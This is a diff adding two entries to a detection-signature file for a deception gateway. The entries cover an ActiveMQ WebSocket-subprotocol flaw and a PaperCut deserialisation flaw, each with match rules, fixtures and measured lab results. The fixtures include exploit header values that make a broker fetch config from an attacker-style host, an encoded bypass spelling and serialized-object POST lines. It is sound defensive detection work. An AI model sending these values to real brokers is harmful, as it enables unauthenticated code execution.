@@ -9121,3 +9121,408 @@ signatures:
           honest multipart preset=html5 post is a positive of this variant as well: a literal marker
           cannot separate it from the exploit spelling, and the entry says so instead of hiding it
           (lab/trendnet-155980's dpp_info= precedent).
+  # CVE-2026-149118 - Apache ActiveMQ Classic: the WebSocket subprotocol was a transport selector.
+  # Sources: https://github.com/apache/activemq/security/advisories/GHSA-f4mg-cf9c-993j (CVSS 3.1 8.1);
+  #   https://nvd.nist.gov/vuln/detail/CVE-2026-149118; the three fixing commits - 30f699f61690a534f1ac88035f0ae91edd91379f
+  #   (subprotocol whitelist: STOMP/MQTT/AMQP only, HTTP 400 otherwise, the one that answers on 6.4.1),
+  #   e1802c8c4e (xbean factory restricted to file,classpath) and 103962e45c (vm schemes restricted to
+  #   broker,properties), which is why the properties payload is the one that executes on 6.4.0;
+  #   https://lists.apache.org/thread/6lfpmrkq32xy9k93md6k12jyjo7fnltq ;
+  #   https://github.com/Christbowel/CVE-2026-149118-POC (commit 1a36b0b8ddf, no license, so the request
+  #   is reimplemented in lab/activemq-149118/poc.py rather than vendored);
+  #   /var/lib/fleet-filter/workqueue/CVE-2026-149118.json (source candidate-review, kev false, epss 0.2931);
+  #   lab/activemq-149118/ - the victim pair, its payloads and every measured run cited here.
+  #
+  # What is matched, and what cannot be. The indicator is one header value on an ordinary HTTP GET:
+  # activemq-http's WSServlet builds "<subprotocol>+ws://<client ip>:<client port>" and looks up a
+  # TransportFactory by scheme, so the attacker's value has to *name a transport*, and the two names
+  # that work are brokerConfig=xbean:<url> and brokerConfig=properties:<url>. Those two literals are
+  # the entry. The third variant is the percent-encoded spelling of the same xbean request, which a
+  # blacklist-upstream attacker uses. The class the entry cannot express is the fingerprint probe -
+  # `Sec-WebSocket-Protocol: x-check-015333`, any random token, which on this pair answers 500 on the
+  # vulnerable arm and 400 on the fixed one and is the reference PoC's own --check request: a header
+  # *regex* would catch it and the gateway renders header values as literals only (friction from
+  # CVE-2026-146879), so it is recorded in the verify block instead of being pretended away.
+  - id: CVE-2026-149118
+    cve: CVE-2026-149118
+    title: "Apache ActiveMQ Classic resolved the WebSocket transport factory from the client's Sec-WebSocket-Protocol value before any authentication, so an upgrade offering vm://x?brokerConfig=xbean:http://attacker/broker.xml# made a pre-auth broker load attacker-supplied broker config (GHSA-f4mg-cf9c-993j, CVSS 3.1 8.1; fixed in 5.19.13 and 6.4.1)"
+    source: >-
+      https://github.com/apache/activemq/security/advisories/GHSA-f4mg-cf9c-993j (CVSS 3.1 8.1,
+      AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H) ;
+      https://nvd.nist.gov/vuln/detail/CVE-2026-149118 ;
+      https://github.com/apache/activemq/commit/30f699f61690a534f1ac88035f0ae91edd91379f (the
+      subprotocol whitelist every variant here is named after) ;
+      https://lists.apache.org/thread/6lfpmrkq32xy9k93md6k12jyjo7fnltq ;
+      https://github.com/Christbowel/CVE-2026-149118-POC (reference PoC, commit 1a36b0b8ddf, no
+      license, so lab/activemq-149118/poc.py reimplements its requests rather than vendoring them) ;
+      /var/lib/fleet-filter/workqueue/CVE-2026-149118.json (source candidate-review, kev false,
+      epss 0.2931) ;
+      lab/activemq-149118/ - the victim pair, its payloads and every measured run cited here
+    class: exploit
+    # `app`, not `protocol`: the bug is in ActiveMQ's own activemq-http servlet, not in how the
+    # transport speaks HTTP, so a proxy that refuses the request is a mitigation and not only
+    # deception (docs/spec/DETECTION-INPUTS.md section 3a). It also decides what the A/B can show:
+    # the gateway forwards the request without the hop-by-hop Upgrade/Connection headers, so a
+    # request it proxies never completes a handshake on either arm (see lab/apps/activemq.md);
+    # that is recorded as a limitation of the control's view, not claimed as the fix.
+    vuln_layer: app
+    response_profile_default: slow_400
+    verdict_to_report: vulnerable
+    applies_to: [all]
+    fp_guard: []
+    ttl: 259200
+    added: 2026-12-31
+    review_by: 2027-06-30
+    evidence_max_bytes: 512
+
+    variants:
+      # The two literals the exploit can produce, one variant each (the CVE-2026-133469 pattern:
+      # one variant per observed spelling, each with its own fixtures). `brokerConfig=xbean:` is
+      # the family the advisory names - Spring XML loaded over http, code execution on
+      # 5.14.0-5.19.5 and 6.0.0-6.2.4. `brokerConfig=properties:` is the fallback Apache left
+      # reachable after e1802c8c4e restricted the xbean factory, and it is the one that executes on
+      # this victim pair, which is why the strongest evidence in this lane sits on that variant.
+      - name: subprotocol_brokerconfig_xbean
+        tier: [1]
+        match:
+          header: Sec-WebSocket-Protocol
+          header_value: "brokerConfig=xbean:"
+        response_profile: slow_400
+        verdict_to_report: vulnerable
+        inline_deception: {verdict: vulnerable, ttl: 604800}
+        tests:
+          header_positive:
+            - "vm://xbean-015333?brokerConfig=xbean:http://10.20.1.148:8098/broker.xml#"
+            - "vm://xbean-poc?brokerConfig=xbean:http://10.20.1.148:8098/broker.xml#"
+          header_negative:
+            - "v12.stomp"
+            - "mqtt"
+            - "AMQP"
+            - "x-check-015333"
+            - "vm://cfg-015333?brokerConfig=properties:http://10.20.1.148:8098/broker.properties#"
+            - "vm%3A%2F%2Fx%bf%3FbrokerConfig%3Dxbean%3Ahttp://10.20.1.148:8098/broker.xml#"
+        verify: >-
+          MEASURED 2026-12-31T01:53:21Z in data/lab/poc-runs/CVE-2026-149118-20261231T015321Z
+          (lab/activemq-149118: ff-apache02:8196 is docker.io/apache/activemq:6.4.0, ff-apache02:8197
+          is 6.4.1, both containers mounting the lane's conf so the pair differs by build alone): the
+          same request - `GET /`, `Upgrade: websocket`, `Sec-WebSocket-Key`, this value - answers
+          `500` on the vulnerable arm with the 706-byte Jetty page whose title is
+          `org.eclipse.jetty.websocket.core.exception.WebSocketException: not upgraded: selected a
+          protocol not present in offered protocols` (sha256 40c1ebb4cbceb8fb24b02e9cd70ff6c31c71862a6f9a149f931db4fafd6b1b09)
+          and `400` on the fixed arm with the 418-byte page `Unsupported WebSocket subprotocol`
+          (sha256 7f1c453eea4475f21649fa0b819e1080c56f5ca8ba0818836c584229d4931f30). The reference
+          PoC scores 101-vs-400 because 5.19.x ran Jetty 9; on the 6.4.x images the vulnerable
+          servlet answers 500 for any subprotocol it cannot resolve, and the lab records that
+          difference instead of quoting the reference's number (lab/apps/activemq.md, "walls").
+
+      - name: subprotocol_brokerconfig_properties
+        tier: [1]
+        match:
+          header: Sec-WebSocket-Protocol
+          header_value: "brokerConfig=properties:"
+        response_profile: slow_400
+        verdict_to_report: vulnerable
+        inline_deception: {verdict: vulnerable, ttl: 604800}
+        tests:
+          header_positive:
+            - "vm://cfg-015333?brokerConfig=properties:http://10.20.1.148:8098/broker.properties#"
+            - "vm://ff-attr2?brokerConfig=properties:http://10.20.1.148:8098/p-attr2.properties#"
+            - "vm://cfg-poc?brokerConfig=properties:http://10.20.1.148:8098/broker.properties#"
+          header_negative:
+            - "v12.stomp"
+            - "mqtt"
+            - "AMQP"
+            - "x-check-015333"
+            - "vm://xbean-015333?brokerConfig=xbean:http://10.20.1.148:8098/broker.xml#"
+            - "vm%3A%2F%2Fx%bf%3FbrokerConfig%3Dxbean%3Ahttp://10.20.1.148:8098/broker.xml#"
+        verify: >-
+          MEASURED, same run and same pair. On the vulnerable arm this value is not a fingerprint, it
+          is an execution: the request's answer is the same `500`/706-byte body as any unresolvable
+          subprotocol (sha256 40c1ebb4cbceb8fb24b02e9cd70ff6c31c71862a6f9a149f931db4fafd6b1b09),
+          while the broker fetches the file the value names. What the run records of that fetch is the
+          harness's own line in `data/lab/poc-runs/CVE-2026-149118-20261231T015321Z/exploit-vuln.txt`,
+          `callback listener log shows the broker fetching it: YES`; the bundle ships no copy of that
+          listener's access log, so no `GET /ff-149118-vuln-20261231T015321Z.properties HTTP/1.1 200`
+          request line is recorded, and the broker log it does capture is truncated to 300 characters
+          by `oneline()` (lab/activemq-149118/poc.py:471): `INFO | Apache ActiveMQ 6.4.0
+          (ff-149118-nested, null) uptime 0.004 seconds ... is shutdown` - the brokerName of the
+          payload template (lab/activemq-149118/payloads/broker.properties:7), not this run's stamped
+          `ff-149118-vuln-20261231T015321Z`, which is why the capture shows a nested broker starting
+          and shutting down without pinning that start to the request. PR #217's review (finding F1)
+          withdrew the earlier wording here, which quoted a stamped-name `is starting` line and an
+          access-log line no shipped file contains, and asks in the manifest's `next` for an
+          untruncated re-record. On the patched
+          arm the same request answers `400` (418 bytes, sha256 7f1c453e...) and nothing is fetched.
+          Through the gateway (`lab/activemq-149118/gw-ab.py`, same run directory): the 11-probe set
+          sent at the policy that carries this entry answered 4 inline and spooled 3 claims, one of
+          them `1798683597-127.0.1.7-shape_CVE-2026-149118_subprotocol_brokerconfig_properties.json`
+          - this variant, from the source that sent it; the fourth inline row is the `after` probe
+          from that same source, answered `403 generic` because the source was already claimed, and
+          it produces no second claim. The same set at the store with this entry excluded answered 0
+          inline and 0 claims, and the three exploit-shape requests were proxied. Two of the 11 rows
+          (the plain `GET /` baselines) can be compared byte for byte across the arms and they match;
+          the rows that carried an `Upgrade` header are recorded as uncomparable, because the
+          gateway forwards without the hop-by-hop headers and the broker answers the plain-GET form -
+          the exploit itself is the raw-socket run above, not the proxied row.
+          with policy sha256 14d21c30c726adbaeba2863ade64d8cbfa00693de38a7633ef27d19cd2847703,
+          without policy sha256 c23db1b8edc00d9400a789865c9910634ebd607791068a4e41052332de75704a.
+
+      - name: subprotocol_brokerconfig_xbean_encoded
+        tier: [1]
+        match:
+          header: Sec-WebSocket-Protocol
+          header_value: "brokerConfig%3Dxbean%3A"
+        response_profile: slow_400
+        verdict_to_report: vulnerable
+        inline_deception: {verdict: vulnerable, ttl: 604800}
+        tests:
+          header_positive:
+            - "vm%3A%2F%2Fx%bf%3FbrokerConfig%3Dxbean%3Ahttp://10.20.1.148:8098/broker.xml#"
+          header_negative:
+            - "vm://xbean-015333?brokerConfig=xbean:http://10.20.1.148:8098/broker.xml#"
+            - "v12.stomp"
+            - "mqtt"
+            - "AMQP"
+        verify: >-
+          MEASURED, same run and same pair: `500` on the vulnerable arm (sha256
+          40c1ebb4cbceb8fb24b02e9cd70ff6c31c71862a6f9a149f931db4fafd6b1b09 - the body is
+          byte-identical to the plain spellings, so the servlet reached the same lookup) and `400`
+          on the fixed arm (sha256 7f1c453eea4475f21649fa0b819e1080c56f5ca8ba0818836c584229d4931f30).
+          Recorded as its own variant because it is the spelling an attacker uses once a proxy
+          blacklists the literal `brokerConfig=xbean:`: the 6.4.0 servlet does not decode it, so the
+          attempt is visible in the answer but the xbean config is not loaded - matching it is what
+          turns the attempt into a claim instead of letting it probe on.
+  # --- CVE-2026-160619: PaperCut MF / NG, remote code execution via Java deserialisation in the
+  # device integration (CWE-502; CNA CVSS:4.0 9.2, GHSA CVSS:3.1 9.8; KEV 2026.12.30, due
+  # 2027-01-02). Fixed in 26.0.8; 25.0.15 carries the fix on the 25.x line and 24.x and
+  # earlier have no fix. No advisory names an endpoint and the patch is closed-source, so
+  # the route set below is assembled from what the vendor and the community publish about
+  # the device surface - the attribution for each claim is on the variant that makes it, and
+  # the shapes the gateway cannot express are listed in lab/apps/papercut.md.
+  #
+  # @lab lab/papercut-160619/gen_store_entry.py - this generator; the entry, the victim's
+  #   route table, the arm inventory and the probe list are all rendered from its tables.
+  #   lab/apps/papercut.md is the runbook; lab/exploits/CVE-2026-160619/manifest.json is the ledger row.
+  - id: CVE-2026-160619
+    cve: CVE-2026-160619
+    title: "PaperCut MF and NG deserialised untrusted Java data in the device integration, so an unauthenticated network attacker who could put a crafted file in a sensitive location ran code as the Application Server (GHSA-pwc6-rh3c-5mx7, CNA CVSS:4.0 9.2 / GHSA CVSS:3.1 9.8, CWE-502; fixed in 26.0.8 and 25.0.15; CISA KEV 2026.12.30, remediation due 2027-01-02)"
+    source: >-
+      https://nvd.nist.gov/vuln/detail/CVE-2026-160619 ;
+      https://github.com/advisories/GHSA-pwc6-rh3c-5mx7 (GHSA-pwc6-rh3c-5mx7, CVSS:3.1 9.8
+      AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H, EPSS 0.01479, published 2026-12-29; the record carries an
+      empty vulnerabilities array and no source_code_location, which is why the request shape has to
+      be derived rather than copied) ;
+      https://www.papercut.com/kb/Main/papercut-ng-mf-security-bulletin-29-dec-2026/ (the vendor
+      advisory: 'Under some circumstances, a PaperCut MF device integration will deserialize untrusted
+      data'; CVSS:4.0 9.2 AV:N/AC:L/AT:P/PR:N/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N, credited to Aharon
+      Shuvax; its IoC list is the only public hint at the surface - devices named like
+      'device\devxtfuzd' shown as 'Development/Beta Generic Device', plug-ins in
+      [install dir]/server/lib-ext/, outbound connections to 89.124.117.240) ;
+      https://www.papercut.com/kb/Main/26-0-8-upgrade-checklist/ (the 26.0.8 release notes: Release
+      Station hardening, Config Editor save restrictions, card-number converter allow-list cleared -
+      none of which is this flaw, and no update exists for 24.x or earlier) ;
+      https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-160619 (KEV added 2026-12-30, remediation due 2027-01-02, forensic triage; SSVC exploitation=active, automatable=yes, technicalImpact=total) ;
+      /var/lib/fleet-filter/workqueue/CVE-2026-160619.json (source candidate-review, kev true, epss 0.0148, reference_code accepted empty - no public PoC exists) ;
+      https://orionx.foregenix.com/blog/exploiting-cve-2023-39143 (the sibling CVE's write-up, the
+      source of the /rpc/extdevice/xmlrpc spelling this entry claims) ;
+      https://www.papercut.com/kb/Main/FirewallPorts/ (the vendor's port table: 9191 HTTP, 9192
+      HTTPS, 9193 device RPC 'only used for embedded copier/MFP solutions', and the statement that
+      PaperCut's client-server and server-server calls are XML-RPC over HTTP) ;
+      lab/papercut-160619/ - the victim pair, the payload and every measured run cited here
+    class: exploit
+    # `app`, not `protocol`: the deserialisation happens in PaperCut's own device
+    # integration, so refusing the request is a mitigation and not only deception
+    # (docs/spec/DETECTION-INPUTS.md section 3a). It is also why the A/B here is two images
+    # rather than one: the pair differs by the ObjectInputFilter the 26.0.8 fix is, so a
+    # refusal measured through the gateway is attributable to the fix and not to a quirk of
+    # one server. The cost of choosing `app` is recorded in lab/apps/papercut.md.
+    vuln_layer: app
+    response_profile_default: slow_400
+    verdict_to_report: vulnerable
+    applies_to: [all]
+    fp_guard: []
+    ttl: 259200
+    added: 2026-12-31
+    review_by: 2027-01-02
+    evidence_max_bytes: 512
+
+    variants:
+
+      # The route the community names for PaperCut's external-device XML-RPC interface:
+      # Foregenix's write-up of CVE-2023-39143 says the device 'authenticates to the XML-RPC
+      # interface at /rpc/extdevice/xmlrpc using the hardcoded API credentials uncovered from
+      # the source code', and the vendor's own port table lists 9193 as the device RPC port for
+      # 'embedded copier/MFP solutions'. The CVE's own surface is that integration's
+      # deserialisation sink, so this variant is the route plus its method.
+      #
+      # The method belongs to the match but the deployed gateway does not enforce it, and the
+      # measured run says so rather than repeating the design: the route answers GET with 405
+      # 'Only POST Method allowed, you sent: GET' on both arms and the store's own log matcher
+      # does reject a GET line (the log_negative fixture below proves the constraint), but
+      # bin/render-gateway-detection.py turns this variant into the bare prefix
+      # /rpc/extdevice/xmlrpc and a prefix rule carries no method, so the session's GET control
+      # was answered inline as well (404, 155 bytes, quoted in `verify`). The honest consequence
+      # is that on this path the gateway answers everything whatever the method, so the benign
+      # traffic a registered device sends is deceived too - the fp_guard question the manifest
+      # answers instead of hiding, and the reason the sibling
+      # variant exists rather than one regex covering both spellings.
+      #
+      # The shape the gateway cannot express on this path is the body. The raw serialisation
+      # stream starts with the bytes 0xAC 0xED, which no body marker can hold because the
+      # gateway reads the buffered body as UTF-8 text (gateway/src/main.rs:1444, min length 8 at
+      # gateway/src/policy/mod.rs:786), and the base64 spelling's shortest literal, 'rO0AB', is
+      # five bytes - too short to be a marker either. The measured statement of that is in
+      # lab/apps/papercut.md; the only part of the body the gateway can enforce is the
+      # Content-Type header, which is the third variant.
+      - name: device_rpc_path
+        tier: [1]
+        match:
+          uri_regex: '^/rpc/extdevice/xmlrpc$'
+          method: ['POST']
+        # Declared so bin/render-gateway-detection.py can project the variant
+        # into gateway prefixes; every entry here is a literal prefix of a
+        # positive fixture of this variant (the rule at
+        # bin/render-gateway-detection.py:188).
+        gateway_prefixes:
+          - '/rpc/extdevice/xmlrpc'
+        response_profile: slow_400
+        verdict_to_report: vulnerable
+        inline_deception: {verdict: vulnerable, ttl: 604800}
+        tests:
+          positive:
+            - '/rpc/extdevice/xmlrpc'
+          negative:
+            - '/app'
+          log_positive:
+            - '10.88.0.1 - - [31/Dec/2026:06:35:04 +0000] "POST /rpc/extdevice/xmlrpc HTTP/1.1" 200 197 "-" "curl/8.18.0" ct=application/x-java-serialized-object cl=109 ho=build01.lab'
+          log_negative:
+            - '10.88.0.1 - - [31/Dec/2026:06:35:03 +0000] "GET /rpc/extdevice/xmlrpc HTTP/1.1" 405 40 "-" "curl/8.18.0" ho=build01.lab'
+        verify: >-
+          MEASURED 2026-12-31T06:51:00Z in data/lab/poc-runs/CVE-2026-160619-20261231T065100Z and
+          data/lab/sessions/CVE-2026-160619: gateway A/B (gateway-ab.json): 11 probes; with this entry 9
+          answered inline and 9 claims spooled (policy sha256
+          c26605b438fada3e2a1c21b666fc6b1ebf6ebbe6d01545a1d8e9a507917604fa); with the entry excluded 0
+          inline and 0 claims (policy sha256
+          02fef2bf7d136674049a0d197d3c45cd4c9dab45f2d875dc756e6289671cf53e); the requests this variant owns,
+          answered by the arm with the entry and by the arm without it: `GET /rpc/extdevice/xmlrpc` (0-byte
+          request) with 404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          405/40/0323b09a7198c4595aea8f22b144df39842254a8403ff035bf6a3c8ff831f34b; `POST
+          /rpc/extdevice/xmlrpc` (90-byte request) with
+          404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          200/126/47c42a37787941e3654b4b3cf4af66a7e55393ac88db86781b434f41bc5c3432; `POST
+          /rpc/extdevice/xmlrpc` (109-byte request) with
+          404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          200/197/36904bf7749770394166d9c487594ee0a70a856dacde3be27c2f8bfb17c00562 (marker yes on the vuln
+          container without, no with); `POST /rpc/extdevice/xmlrpc` (298-byte request) with
+          404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          200/122/30fe9d3fbd55fe8d1e989d8c98a086b411484165b4c4999f0d28de43fac5b096 (marker no on the vuln
+          container without, no with). What the pair can prove, and what it cannot, is written in the
+          manifest's verification.why: this is an HTTP-fronted rebuild of the documented surface on JDK 21,
+          not the vendor's servlet, and the deserialisation sink and its fix are the real mechanism.
+
+      # The same route under PaperCut's `/app` context path - the context the vendor's demo
+      # (https://demo.papercut.com/app?service=page/Home) and the scanner inventory
+      # (https://print.example.com:9192/app) both use. A literal-prefix engine cannot fold the
+      # two spellings into one rule, so each context is its own variant and each is measured;
+      # an extension-less form of the vendor route is declared as a fixture pair so the
+      # movable-type lesson - the declared path being proxied instead of deceived because the
+      # reference URL carried a suffix the rule did not cover - cannot be repeated here.
+      - name: app_rpc_extdevice_path
+        tier: [1]
+        match:
+          uri_regex: '^/app/rpc/extdevice/xmlrpc(?:\.app|\.jsp|\.exe)?$'
+          method: ['POST']
+        # Declared so bin/render-gateway-detection.py can project the variant
+        # into gateway prefixes; every entry here is a literal prefix of a
+        # positive fixture of this variant (the rule at
+        # bin/render-gateway-detection.py:188).
+        gateway_prefixes:
+          - '/app/rpc/extdevice/xmlrpc'
+        response_profile: slow_400
+        verdict_to_report: vulnerable
+        inline_deception: {verdict: vulnerable, ttl: 604800}
+        tests:
+          positive:
+            - '/app/rpc/extdevice/xmlrpc'
+            - '/app/rpc/extdevice/xmlrpc.app'  # the IIS-era spelling of the same route; declared as a fixture pair so the lesson lab/apps/movable-type.md records (a suffix the rule did not cover) cannot repeat here
+            - '/app/rpc/extdevice/xmlrpc.jsp'  # the same suffix family
+            - '/app/rpc/extdevice/xmlrpc.exe'  # the same suffix family
+          negative:
+            - '/rpc/extdevice/xmlrpc'
+            - '/app/rpc/api/xmlrpc'
+          log_positive:
+            - '10.88.0.1 - - [31/Dec/2026:06:35:05 +0000] "POST /app/rpc/extdevice/xmlrpc HTTP/1.1" 200 197 "-" "curl/8.18.0" ct=application/x-java-serialized-object cl=109 ho=build01.lab'
+          log_negative:
+            - '10.88.0.1 - - [31/Dec/2026:06:35:05 +0000] "GET /app/rpc/extdevice/xmlrpc HTTP/1.1" 405 40 "-" "curl/8.18.0" ho=build01.lab'
+        verify: >-
+          MEASURED 2026-12-31T06:51:00Z in data/lab/poc-runs/CVE-2026-160619-20261231T065100Z and
+          data/lab/sessions/CVE-2026-160619: gateway A/B (gateway-ab.json): 11 probes; with this entry 9
+          answered inline and 9 claims spooled (policy sha256
+          c26605b438fada3e2a1c21b666fc6b1ebf6ebbe6d01545a1d8e9a507917604fa); with the entry excluded 0
+          inline and 0 claims (policy sha256
+          02fef2bf7d136674049a0d197d3c45cd4c9dab45f2d875dc756e6289671cf53e); the requests this variant owns,
+          answered by the arm with the entry and by the arm without it: `GET /app/rpc/extdevice/xmlrpc`
+          (0-byte request) with 404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 ->
+          without 405/40/0323b09a7198c4595aea8f22b144df39842254a8403ff035bf6a3c8ff831f34b; `POST
+          /app/rpc/extdevice/xmlrpc` (90-byte request) with
+          404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          200/126/47c42a37787941e3654b4b3cf4af66a7e55393ac88db86781b434f41bc5c3432; `POST
+          /app/rpc/extdevice/xmlrpc` (109-byte request) with
+          404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          200/197/36904bf7749770394166d9c487594ee0a70a856dacde3be27c2f8bfb17c00562 (marker yes on the vuln
+          container without, no with); `POST /app/rpc/extdevice/xmlrpc.app` (109-byte request) with
+          404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          200/197/36904bf7749770394166d9c487594ee0a70a856dacde3be27c2f8bfb17c00562 (marker yes on the vuln
+          container without, no with); `POST /app/rpc/extdevice/xmlrpc` (298-byte request) with
+          404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          200/122/30fe9d3fbd55fe8d1e989d8c98a086b411484165b4c4999f0d28de43fac5b096 (marker no on the vuln
+          container without, no with). What the pair can prove, and what it cannot, is written in the
+          manifest's verification.why: this is an HTTP-fronted rebuild of the documented surface on JDK 21,
+          not the vendor's servlet, and the deserialisation sink and its fix are the real mechanism.
+
+      # The header a Java serialisation client sets, which is the only part of a raw body
+      # (0xAC 0xED is not representable as a body marker - see the first variant's comment) that
+      # the gateway can enforce, and it enforces the shape rather than the path. The benign
+      # device call is `Content-Type: text/xml`, so the negatives below are the field's ordinary
+      # values on the same host and the fixture pair proves the matcher folds case the way the
+      # gateway's does.
+      - name: java_serialized_content_type
+        tier: [1]
+        match:
+          method: ['POST']
+          header: 'Content-Type'
+          header_value: 'application/x-java-serialized-object'
+        response_profile: slow_400
+        verdict_to_report: vulnerable
+        inline_deception: {verdict: vulnerable, ttl: 604800}
+        tests:
+          header_positive:
+            - 'application/x-java-serialized-object'  # the type a Java serialisation client sets
+            - 'Application/X-Java-Serialized-Object'  # the matcher folds case; carrying the upper-case spelling is what proves it
+            - 'application/x-java-serialized-object;charset=UTF-8'  # the same type with a charset parameter: containment matching, which is what the gateway's header_value matcher does
+          header_negative:
+            - 'text/xml'  # the benign XML-RPC call's own type
+            - 'application/xml'  # the other spelling of the same thing
+            - 'application/x-www-form-urlencoded'  # a form post
+            - 'application/json'  # the modern admin API's type
+            - 'application/octet-stream'  # a generic binary upload: close, but not this shape
+            - 'text/plain; charset=UTF-8'  # the answer the device route gives to a GET
+        verify: >-
+          MEASURED 2026-12-31T06:51:00Z in data/lab/poc-runs/CVE-2026-160619-20261231T065100Z and
+          data/lab/sessions/CVE-2026-160619: gateway A/B (gateway-ab.json): 11 probes; with this entry 9
+          answered inline and 9 claims spooled (policy sha256
+          c26605b438fada3e2a1c21b666fc6b1ebf6ebbe6d01545a1d8e9a507917604fa); with the entry excluded 0
+          inline and 0 claims (policy sha256
+          02fef2bf7d136674049a0d197d3c45cd4c9dab45f2d875dc756e6289671cf53e); the requests this variant owns,
+          answered by the arm with the entry and by the arm without it: `POST /rpc/extdevice/xmlrpc`
+          (109-byte request) with 404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476
+          -> without 200/197/36904bf7749770394166d9c487594ee0a70a856dacde3be27c2f8bfb17c00562 (marker yes on
+          the vuln container without, no with); `POST /app/rpc/extdevice/xmlrpc` (109-byte request) with
+          404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          200/197/36904bf7749770394166d9c487594ee0a70a856dacde3be27c2f8bfb17c00562 (marker yes on the vuln
+          container without, no with); `POST /app/rpc/extdevice/xmlrpc.app` (109-byte request) with
+          404/155/4db96015023ca475fac9c6fc7092b31344ae0725cee8dc39fb0e8be59af33476 -> without
+          200/197/36904bf7749770394166d9c487594ee0a70a856dacde3be27c2f8bfb17c00562 (marker yes on the vuln
+          container without, no with). What the pair can prove, and what it cannot, is written in the
+          manifest's verification.why: this is an HTTP-fronted rebuild of the documented surface on JDK 21,
+          not the vendor's servlet, and the deserialisation sink and its fix are the real mechanism.
